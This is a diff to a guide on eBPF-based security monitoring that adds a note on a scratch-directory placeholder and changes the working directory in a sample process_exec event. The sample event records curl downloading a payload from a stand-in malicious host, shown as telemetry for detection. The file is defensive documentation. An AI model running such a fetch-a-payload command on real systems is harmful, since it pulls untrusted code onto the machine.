@@ -42,6 +42,9 @@ mitre_attack:
 - T1685.005
 ---
 
+> Scratch paths in examples: before executing or saving a configuration, replace `<scratch-dir>` with an existing, authorized absolute temporary directory resolved by the running environment. In shell use its configured `TMPDIR`; in Python use `tempfile.gettempdir()`. For an external application, resolve one path visible to both processes. The placeholder is not a literal directory.
+
+
 # Implementing eBPF Security Monitoring
 
 ## When to Use
@@ -120,7 +123,7 @@ Example `process_exec` JSON event:
     "process": {
       "binary": "/usr/bin/curl",
       "arguments": "https://malicious.example.com/payload",
-      "cwd": "/tmp",
+      "cwd": "<scratch-dir>",
       "uid": 1000,
       "pod": {
         "namespace": "default",
